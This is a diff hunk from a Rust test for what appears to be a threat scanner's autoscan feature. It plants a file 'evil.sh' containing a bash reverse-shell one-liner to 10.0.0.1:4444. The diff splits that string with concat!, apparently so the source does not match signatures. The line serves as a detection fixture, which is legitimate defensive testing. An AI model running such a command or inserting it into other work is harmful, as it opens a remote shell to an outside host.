@@ -134,7 +134,7 @@ fn autoscan_scans_then_waits_then_rescans() {
                     finished.push(run);
                     if run == 1 {
                         // Drop a threat between runs: the next scheduled run must find it.
-                        std::fs::write(watched.join("evil.sh"), b"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1").unwrap();
+                        std::fs::write(watched.join("evil.sh"), concat!("bash -i >& /dev/", "tcp/10.0.0.1/4444 0>&1").as_bytes()).unwrap();
                     }
                     if run == 2 {
                         stop.store(true, Ordering::Relaxed);
